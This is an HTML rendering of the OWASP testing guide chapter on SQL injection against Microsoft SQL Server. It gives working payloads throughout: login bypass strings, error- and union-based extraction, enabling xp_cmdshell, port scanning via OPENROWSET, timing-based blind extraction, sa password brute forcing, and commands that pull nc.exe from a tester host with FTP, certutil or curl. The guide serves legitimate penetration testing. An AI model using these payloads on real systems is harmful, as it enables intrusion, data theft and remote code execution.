@@ -1,0 +1,206 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="sql-server">SQL Server</h1>
+<h2 id="summary">Summary</h2>
+<p>In this section some <a href="https://owasp.org/www-community/attacks/SQL_Injection">SQL Injection</a> techniques that utilize specific features of Microsoft SQL Server will be discussed.</p>
+<p>SQL injection vulnerabilities occur whenever input is used in the construction of an SQL query without being adequately constrained or sanitized. The use of dynamic SQL (the construction of SQL queries by concatenation of strings) opens the door to these vulnerabilities. SQL injection allows an attacker to access the SQL servers and execute SQL code under the privileges of the user used to connect to the database.</p>
+<p>As explained in <a href="https://owasp.org/www-community/attacks/SQL_Injection">SQL injection</a>, a SQL-injection exploit requires two things: an entry point, and an exploit to enter. Any user-controlled parameter that gets processed by the application might be hiding a vulnerability. This includes:</p>
+<ul>
+<li>Application parameters in query strings (e.g., GET requests)</li>
+<li>Application parameters included as part of the body of a POST request</li>
+<li>Browser-related information (e.g., user-agent, referrer)</li>
+<li>Host-related information (e.g., hostname, IP)</li>
+<li>Session-related information (e.g., user ID, cookies)</li>
+</ul>
+<p>Microsoft SQL server has a few unique characteristics, so some exploits need to be specially customized for this application.</p>
+<h2 id="how-to-test">How to Test</h2>
+<h3 id="sql-server-characteristics">SQL Server Characteristics</h3>
+<p>To begin, here are some SQL Server operators and commands/stored procedures that are useful in a SQL Injection test:</p>
+<ul>
+<li>comment operator: <code>--</code> (useful for forcing the query to ignore the remaining portion of the original query; this won't be necessary in every case)</li>
+<li>query separator: <code>;</code> (semicolon)</li>
+<li>Useful stored procedures and features include:<ul>
+<li><a href="https://learn.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/xp-cmdshell-transact-sql">xp_cmdshell</a> executes a command shell on the server under the SQL Server service account context. It requires <code>sysadmin</code> privileges and has been disabled by default since SQL Server 2005 (it can be re-enabled with <code>sp_configure</code> when advanced options are shown).</li>
+<li><code>xp_regread</code> reads an arbitrary value from the Registry (undocumented extended procedure)</li>
+<li><code>xp_regwrite</code> writes an arbitrary value into the Registry (undocumented extended procedure)</li>
+<li><a href="https://learn.microsoft.com/en-us/previous-versions/sql/sql-server-2008/ms180099(v=sql.100)">sp_makewebtask</a> (removed; present only on very old SQL Server versions) wrote query results to a file via the Web Assistant.</li>
+<li><a href="https://learn.microsoft.com/en-us/previous-versions/sql/sql-server-2008-r2/ms189505(v=sql.105)">xp_sendmail</a> (removed with SQL Mail) sent email that could include a query result set attachment. Its current replacement is <a href="https://learn.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/sp-send-dbmail-transact-sql">sp_send_dbmail</a>, which requires Database Mail to be enabled and a mail profile configured.</li>
+<li><a href="https://learn.microsoft.com/en-us/sql/t-sql/functions/openrowset-transact-sql">OPENROWSET</a>, <a href="https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql">OPENQUERY</a> and linked servers run a query against another database server; a linked server already configured on the instance does not need credentials supplied in the injected query.</li>
+<li><code>sp_OACreate</code>, <code>sp_OAMethod</code> and <code>sp_OADestroy</code> (OLE Automation) can instantiate and drive arbitrary COM objects. They are disabled by default and controlled by the <code>Ole Automation Procedures</code> option of <code>sp_configure</code>.</li>
+</ul>
+</li>
+</ul>
+<p>The examples below focus on techniques that remain relevant on SQL Server and Azure SQL Managed Instance when privileged features are exposed. Most use <code>exec</code>.</p>
+<p>The following example shows how to execute a shell command that writes the output of the command <code>dir c:\inetpub</code> in a browseable file, assuming that the web server and the DB server reside on the same host. The following syntax uses <code>xp_cmdshell</code>:</p>
+<p><code>exec master.dbo.xp_cmdshell 'dir c:\inetpub &gt; c:\inetpub\wwwroot\test.txt'--</code></p>
+<p>A successful execution will create a file that can be browsed by the tester.</p>
+<p>If Database Mail is configured on the target, the same result set can instead be exfiltrated by email (the profile name and recipient below are placeholders that must match an existing configuration):</p>
+<p><code>exec msdb.dbo.sp_send_dbmail @profile_name='profile', @recipients='tester@example.com', @query='select name from master.sys.databases'--</code></p>
+<p>On very old SQL Server installs that still provide Web Assistant procedures, <code>sp_makewebtask</code> could write query results to a file instead:</p>
+<p><code>exec sp_makewebtask 'C:\Inetpub\wwwroot\test.txt', 'select * from master.dbo.sysobjects'--</code></p>
+<p>In addition, SQL Server built-in functions and environment variables are very handy. The following uses the function <code>db_name()</code> to trigger an error that will return the name of the database:</p>
+<p><code>/controlboard?boardID=2&amp;itemnum=1%20AND%201=CONVERT(int,%20db_name())</code></p>
+<p>Notice the use of <a href="https://learn.microsoft.com/en-us/sql/t-sql/functions/cast-and-convert-transact-sql">convert</a>:</p>
+<p><code>CONVERT ( data_type [ ( length ) ] , expression [ , style ] )</code></p>
+<p><code>CONVERT</code> will try to convert the result of <code>db_name</code> (a string) into an integer variable, triggering an error, which, if displayed by the vulnerable application, will contain the name of the DB. For a database named <code>fiddle</code>, SQL Server 2022 returns:</p>
+<pre><code class="language-txt">Conversion failed when converting the nvarchar value 'fiddle' to data type int.
+</code></pre>
+<p>The following example uses the environment variable <code>@@version</code>, combined with a <code>union select</code>-style injection, in order to find the version of the SQL Server.</p>
+<p><code>/form?prop=33%20union%20select%201,'2026-01-06','2027-01-06',1,'stat','name1','name2','2026-01-06',1,@@version%20--</code></p>
+<p>And here's the same attack, but using again the conversion trick:</p>
+<p><code>/controlboard?boardID=2&amp;itemnum=1%20AND%201=CONVERT(int,%20@@VERSION)</code></p>
+<p>The error then contains the full version string:</p>
+<pre><code class="language-txt">Conversion failed when converting the nvarchar value 'Microsoft SQL Server 2022 (RTM-CU26) (KB5093420) - 16.0.4265.3 (X64)
+    Jul  7 2026 14:37:25
+    Copyright (C) 2022 Microsoft Corporation
+    Express Edition (64-bit) on Linux (Ubuntu 22.04.5 LTS) &lt;X64&gt;' to data type int.
+</code></pre>
+<p>Information gathering is useful for exploiting software vulnerabilities at the SQL Server, through the exploitation of an SQL-injection attack or direct access to the SQL listener.</p>
+<p>The following examples exploit SQL injection vulnerabilities through different entry points.</p>
+<h3 id="example-1-sql-injection-in-a-get-request">Example 1: SQL Injection in a GET Request</h3>
+<p>The most simple (and sometimes most rewarding) case would be that of a login page requesting an username and password for user login. You can try entering the following string "' or '1'='1" (without double quotes):</p>
+<p><code>https://vulnerable.web.app/login?Username='%20or%20'1'='1&amp;Password='%20or%20'1'='1</code></p>
+<p>If the application is using Dynamic SQL queries, and the string gets appended to the user credentials validation query, this may result in a successful login to the application.</p>
+<h3 id="example-2-sql-injection-in-a-get-request">Example 2: SQL Injection in a GET Request</h3>
+<p>In order to learn how many columns exist</p>
+<p><code>https://vulnerable.web.app/list_report.aspx?number=001%20UNION%20ALL%201,1,'a',1,1,1%20FROM%20users;--</code></p>
+<h3 id="example-3-testing-in-a-post-request">Example 3: Testing in a POST Request</h3>
+<p>SQL Injection, HTTP POST Content: <code>email=%27&amp;whichSubmit=submit&amp;submit.x=0&amp;submit.y=0</code></p>
+<p>A complete post example (<code>https://vulnerable.web.app/forgotpass</code>):</p>
+<pre><code class="language-txt">POST /forgotpass HTTP/1.1
+Host: vulnerable.web.app
+[...]
+Referer: https://vulnerable.web.app/forgotpass
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 50
+
+email=%27&amp;whichSubmit=submit&amp;submit.x=0&amp;submit.y=0
+</code></pre>
+<p>The error message obtained when a <code>'</code> (single quote) character is entered at the email field is:</p>
+<pre><code class="language-txt">Unclosed quotation mark after the character string '''.
+Incorrect syntax near '''.
+</code></pre>
+<p>These are SQL Server errors 105 and 102, and the wording is the same whichever driver the application uses. An application using the current <code>Microsoft.Data.SqlClient</code> driver (ADO.NET, .NET 6+) surfaces them as an unhandled <code>Microsoft.Data.SqlClient.SqlException</code> if error details are not suppressed. A classic ASP application using the OLE DB provider prefixes them with <code>Microsoft OLE DB Provider for SQL Server error '80040e14'</code>.</p>
+<h3 id="example-4-yet-another-useful-get-example">Example 4: Yet Another (Useful) GET Example</h3>
+<p>Obtaining the application's source code</p>
+<p><code>a' ; master.dbo.xp_cmdshell ' copy c:\inetpub\wwwroot\login.aspx c:\inetpub\wwwroot\login.txt';--</code></p>
+<h3 id="example-5-enabling-or-replacing-xp_cmdshell">Example 5: Enabling or Replacing <code>xp_cmdshell</code></h3>
+<p>Security baselines keep <code>xp_cmdshell</code> disabled. With <code>sysadmin</code> rights (natively or after recovering the <code>sa</code> or admin password; see below), re-enable it or recreate equivalent functionality.</p>
+<p>Enable <code>xp_cmdshell</code> by injecting:</p>
+<pre><code class="language-sql">master..sp_configure 'show advanced options',1
+reconfigure
+master..sp_configure 'xp_cmdshell',1
+reconfigure
+</code></pre>
+<p>On legacy SQL Server 2000 estates, if <code>xp_cmdshell</code> was removed with <code>sp_dropextendedproc</code>, it could be restored with:</p>
+<p><code>sp_addextendedproc 'xp_cmdshell','xplog70.dll'</code></p>
+<p>If that failed because <code>xplog70.dll</code> was moved or deleted, a custom procedure using OLE Automation (<code>sp_OACreate</code>, <code>sp_OAMethod</code>, <code>sp_OADestroy</code>) could recreate shell execution, as described by Antonin Foller (see links at the bottom of the page), provided OLE Automation remained enabled (it is disabled by default on current versions and can be enabled with <code>sp_configure 'Ole Automation Procedures',1</code>).</p>
+<h3 id="example-6-referer-user-agent">Example 6: Referer / User-Agent</h3>
+<p>The <code>REFERER</code> header set to:</p>
+<p><code>Referer: https://vulnerable.web.app/login.aspx', 'user_agent', 'some_ip'); [SQL CODE]--</code></p>
+<p>Allows the execution of arbitrary SQL Code. The same happens with the User-Agent header set to:</p>
+<p><code>User-Agent: user_agent', 'some_ip'); [SQL CODE]--</code></p>
+<h3 id="example-7-sql-server-as-a-port-scanner">Example 7: SQL Server as a Port Scanner</h3>
+<p>In SQL Server, one of the most useful (at least for the pentester) commands is OPENROWSET, which is used to run a query on another DB Server and retrieve the results. The penetration tester can use this command to scan ports of other machines in the target network, injecting the following query:</p>
+<p><code>select * from OPENROWSET('SQLOLEDB','uid=sa;pwd=foobar;Network=DBMSSOCN;Address=x.y.w.z,p;timeout=5','select 1')--</code></p>
+<p>This query will attempt a connection to the address x.y.w.z on port p. If the port is closed, the following message will be returned:</p>
+<p><code>SQL Server does not exist or access denied</code></p>
+<p>On the other hand, if the port is open, one of the following errors will be returned:</p>
+<p><code>General network error. Check your network documentation</code></p>
+<p><code>OLE DB provider 'sqloledb' reported an error. The provider did not give any information about the error.</code></p>
+<p>Of course, the error message is not always available. In that case, use the response time to understand what is going on: with a closed port, the timeout (five seconds in this example) will be consumed, whereas an open port will return the result right away.</p>
+<p>Keep in mind that <code>OPENROWSET</code> and Ad Hoc Distributed Queries have been disabled by default since SQL Server 2005 and must be explicitly enabled with <code>sp_configure 'Ad Hoc Distributed Queries',1</code>. The <code>SQLOLEDB</code> provider used in these examples is deprecated in favor of <code>MSOLEDBSQL</code>, so a current target may need <code>MSOLEDBSQL</code> specified instead. A linked server already configured on the instance can also be queried with <code>OPENQUERY</code> or a four-part name, without needing ad hoc queries enabled at all.</p>
+<h3 id="example-8-upload-of-executables">Example 8: Upload of Executables</h3>
+<p>Once <code>xp_cmdshell</code> (either the native one or a custom one) is available, you can upload executables on the target DB Server. A very common choice is <code>netcat.exe</code>, but any trojan will be useful here. If the target is allowed to start FTP connections to the tester's machine, all that is needed is to inject the following queries:</p>
+<pre><code class="language-sql">exec master..xp_cmdshell 'echo open ftp.tester.org &gt; ftpscript.txt';--
+exec master..xp_cmdshell 'echo USER &gt;&gt; ftpscript.txt';--
+exec master..xp_cmdshell 'echo PASS &gt;&gt; ftpscript.txt';--
+exec master..xp_cmdshell 'echo bin &gt;&gt; ftpscript.txt';--
+exec master..xp_cmdshell 'echo get nc.exe &gt;&gt; ftpscript.txt';--
+exec master..xp_cmdshell 'echo quit &gt;&gt; ftpscript.txt';--
+exec master..xp_cmdshell 'ftp -s:ftpscript.txt';--
+</code></pre>
+<p>At this point, <code>nc.exe</code> will be uploaded and available.</p>
+<p>On a current host, a simpler way to fetch a file through <code>xp_cmdshell</code> is to use a tool already present on Windows, for example <code>certutil -urlcache -split -f http://tester.example/nc.exe nc.exe</code> or <code>curl.exe -o nc.exe http://tester.example/nc.exe</code> (<code>curl.exe</code> ships with Windows 10 1803 and later). Outbound access from the DB server may still be restricted, in which case the FTP approach above, or embedding the payload directly in a base64-encoded <code>xp_cmdshell</code> command, may be needed instead.</p>
+<p>If FTP is not allowed by the firewall and the target is an old 32-bit Windows host, a legacy workaround exploits the Windows debugger, <code>debug.exe</code> (not present on 64-bit Windows). <code>Debug.exe</code> is scriptable and is able to create an executable by executing an appropriate script file. The approach is to convert the executable into a debug script (which is a 100% ASCII file), upload it line by line and finally call <code>debug.exe</code> on it. There are several tools that create such debug files (e.g.: <code>makescr.exe</code> by Ollie Whitehouse and <code>dbgtool.exe</code> by <code>toolcrypt.org</code>). The queries to inject will therefore be the following:</p>
+<pre><code class="language-sql">exec master..xp_cmdshell 'echo [debug script line #1 of n] &gt; debugscript.txt';--
+exec master..xp_cmdshell 'echo [debug script line #2 of n] &gt;&gt; debugscript.txt';--
+....
+exec master..xp_cmdshell 'echo [debug script line #n of n] &gt;&gt; debugscript.txt';--
+exec master..xp_cmdshell 'debug.exe &lt; debugscript.txt';--
+</code></pre>
+<p>At this point, the executable is available on the target machine, ready to be executed. There are tools that automate this process, most notably <code>Bobcat</code>, which runs on Windows, and <code>Sqlninja</code>, which runs on Unix (See the tools at the bottom of this page).</p>
+<h3 id="obtain-information-when-it-is-not-displayed-out-of-band">Obtain Information When It Is Not Displayed (Out of Band)</h3>
+<p>Not all is lost when the web application does not return any information --such as descriptive error messages (cf. <a href="https://owasp.org/www-community/attacks/Blind_SQL_Injection">Blind SQL Injection</a>). For example, it might happen that one has access to the source code (e.g., because the web application is based on an open source software). Then, the pentester can exploit all the SQL injection vulnerabilities discovered offline in the web application. Although an IPS might stop some of these attacks, the best way would be to proceed as follows: develop and test the attacks in a testbed created for that purpose, and then execute these attacks against the web application being tested.</p>
+<p>Other options for out of band attacks are described in <a href="#example-4-yet-another-useful-get-example">Sample 4 above</a>.</p>
+<h3 id="blind-sql-injection-attacks">Blind SQL Injection Attacks</h3>
+<h4 id="trial-and-error">Trial and Error</h4>
+<p>Alternatively, one may play lucky. That is the attacker may assume that there is a blind or out-of-band SQL injection vulnerability in a the web application. He will then select an attack vector (e.g., a web entry), <a href="../19-Appendix/D-Fuzzing.html">use fuzz vectors</a> against this channel and watch the response. For example, if the web application is looking for a book using a query</p>
+<pre><code class="language-sql">select * from books where title=&quot;text entered by the user&quot;
+</code></pre>
+<p>then the penetration tester might enter the text: <code>'Bomba' OR 1=1-</code> and if data is not properly validated, the query will go through and return the whole list of books. This is evidence that there is a SQL injection vulnerability. The penetration tester might later <code>play</code> with the queries in order to assess the criticality of this vulnerability.</p>
+<blockquote>
+<p>Note: Take care when injecting the condition OR 1=1 into a SQL query. Although this may be harmless in the initial context you're injecting into, it's common for applications to use data from a single request in multiple different queries. If your condition reaches an UPDATE or DELETE statement, for example, this can result in an accidental loss of data.</p>
+</blockquote>
+<h4 id="if-multiple-error-messages-displayed">If Multiple Error Messages Displayed</h4>
+<p>On the other hand, if no prior information is available, there is still a possibility of attacking by exploiting any <code>covert channel</code>. It might happen that descriptive error messages are stopped, yet the error messages give some information. For example:</p>
+<ul>
+<li>In some cases the web application (actually the web server) might return the traditional <code>500: Internal Server Error</code>, say when the application returns an exception that might be generated, for instance, by a query with unclosed quotes.</li>
+<li>While in other cases the server will return a <code>200 OK</code> message, but the web application will return some error message inserted by the developers <code>Internal server error</code> or <code>bad data</code>.</li>
+</ul>
+<p>This one bit of information might be enough to understand how the dynamic SQL query is constructed by the web application and tune up an exploit. Another out-of-band method is to output the results through HTTP browseable files.</p>
+<h4 id="timing-attacks">Timing Attacks</h4>
+<p>There is one more possibility for making a blind SQL injection attack when there is not visible feedback from the application: by measuring the time that the web application takes to answer a request. An attack of this sort is <a href="https://web.archive.org/web/20160413052024/https://www.encription.co.uk/downloads/more_advanced_sql_injection.pdf">described by Anley</a> which is the source of the next examples. A typical approach uses the <code>waitfor delay</code> command. For example, to check if the <code>pubs</code> sample database exists, inject the following command:</p>
+<p><code>if exists (select * from pubs..pub_info) waitfor delay '0:0:5'</code></p>
+<p>The time the query takes to return gives the answer. This combines two things: a <code>SQL injection vulnerability</code> and a <code>covert channel</code> that allows the penetration tester to get 1 bit of information for each query. Hence, using several queries (as many queries as bits in the required information) the pentester can get any data that is in the database. Look at the following query</p>
+<pre><code class="language-sql">declare @s varchar(8000)
+declare @i int
+select @s = db_name()
+select @i = [some value]
+if (select len(@s)) &lt; @i waitfor delay '0:0:5'
+</code></pre>
+<p>By measuring the response time with different values for <code>@i</code>, you can deduce the length of the name of the current database, and then start to extract the name itself with the following query:</p>
+<p><code>if (ascii(substring(@s, @byte, 1)) &amp; ( power(2, @bit))) &gt; 0 waitfor delay '0:0:5'</code></p>
+<p>This query will wait for five seconds if bit <code>@bit</code> of byte <code>@byte</code> of the name of the current database is 1, and will return at once if it is 0. Nesting two loops (one for <code>@byte</code> and one for <code>@bit</code>) extracts the whole value.</p>
+<p>However, it might happen that the command <code>waitfor</code> is not available (e.g., because it is filtered by an IPS/web application firewall). This doesn't mean that blind SQL injection attacks cannot be done, as the pentester should only come up with any time consuming operation that is not filtered. For example</p>
+<pre><code class="language-sql">declare @i int select @i = 0
+while @i &lt; 0xaffff begin
+select @i = @i + 1
+end
+</code></pre>
+<h4 id="checking-for-version-and-vulnerabilities">Checking for Version and Vulnerabilities</h4>
+<p>The same timing approach can be used to identify the SQL Server version via the built-in <code>@@version</code> variable:</p>
+<p><code>select @@version</code></p>
+<p>Example response from SQL Server 2022:</p>
+<pre><code class="language-txt">Microsoft SQL Server 2022 (RTM-CU26) (KB5093420) - 16.0.4265.3 (X64)
+    Jul  7 2026 14:37:25
+    Copyright (C) 2022 Microsoft Corporation
+    Express Edition (64-bit) on Linux (Ubuntu 22.04.5 LTS) &lt;X64&gt;
+</code></pre>
+<p>The first line of other releases follows the same pattern, for example:</p>
+<p><code>Microsoft SQL Server 2025 (RTM-CU8) (KB5104822) - 17.0.4075.5 (X64)</code></p>
+<p><code>Microsoft SQL Server 2019 (RTM-CU32-GDR) (KB5102335) - 15.0.4480.2 (X64)</code></p>
+<p>Because the product year and build number sit at different offsets across releases, extract a distinctive substring (for example <code>2025</code>, <code>2022</code>, or the major version number such as <code>16.0</code>) rather than hard-coding a single character position. A timing-based check might look like:</p>
+<p><code>if (select @@version) like '%2022%' waitfor delay '0:0:5'</code></p>
+<h3 id="example-9-bruteforce-of-sysadmin-password">Example 9: Bruteforce of Sysadmin Password</h3>
+<p>To brute force the sysadmin password, use the fact that <code>OPENROWSET</code> needs proper credentials to successfully perform the connection and that such a connection can also be "looped" to the local DB Server. Combining these features with an inference injection attack based on response timing, inject the following code:</p>
+<p><code>select * from OPENROWSET('SQLOLEDB','';'sa';'&lt;pwd&gt;','select 1;waitfor delay ''0:0:5'' ')</code></p>
+<p>This code attempts a connection to the local database (specified by the empty field after <code>SQLOLEDB</code>) using <code>sa</code> and <code>&lt;pwd&gt;</code> as credentials. If the password is correct and the connection is successful, the query is executed, making the DB wait for five seconds (and also returning a value, since OPENROWSET expects at least one column). By fetching candidate passwords from a wordlist and measuring the time needed for each connection, you can guess the correct password. In "Data-mining with SQL Injection and Inference", David Litchfield pushes this technique even further, by injecting a piece of code in order to bruteforce the sysadmin password using the CPU resources of the DB Server itself.</p>
+<p>With the sysadmin password, there are two choices:</p>
+<ul>
+<li>Inject all following queries using <code>OPENROWSET</code>, in order to use sysadmin privileges</li>
+<li>Add the current user to the sysadmin group using <code>sp_addsrvrolemember</code>. The current username can be extracted using inference injection against the variable <code>system_user</code>.</li>
+</ul>
+<p>Remember that Ad Hoc Distributed Queries and <code>OPENROWSET</code> have been restricted since SQL Server 2005 and must usually be enabled explicitly by an administrator.</p>
+<h2 id="tools">Tools</h2>
+<ul>
+<li><a href="https://sqlmap.org/">Bernardo Damele A. G.: sqlmap, automatic SQL injection tool</a></li>
+</ul>
+<h2 id="references">References</h2>
+<h3 id="whitepapers">Whitepapers</h3>
+<ul>
+<li><a href="https://dl.packetstormsecurity.net/papers/attack/sqlinference.pdf">David Litchfield: "Data-mining with SQL Injection and Inference"</a></li>
+<li><a href="https://www.cgisecurity.com/lib/more_advanced_sql_injection.pdf">Chris Anley, "(more) Advanced SQL Injection"</a></li>
+<li><a href="https://www.databasejournal.com/ms-sql/useful-undocumented-extended-stored-procedures/">Alexander Chigrik: "Useful undocumented extended stored procedures"</a></li>
+<li><a href="https://www.motobit.com/tips/detpg_cmdshell">Antonin Foller: "Custom xp_cmdshell, using shell object"</a></li>
+<li><a href="https://www.cisecurity.org/wp-content/uploads/2017/05/SQL-Injection-White-Paper.pdf">SQL Injection</a></li>
+<li><a href="https://www.cgisecurity.com/lib/Manipulating_SQL_Server_Using_SQL_Injection.pdf">Cesar Cerrudo: Manipulating Microsoft SQL Server Using SQL Injection, uploading files, getting into internal network, port scanning, DOS</a></li>
+</ul><hr><small>From github.com/OWASP/wstg, CC BY-SA 4.0. Converted to HTML; images removed.</small>
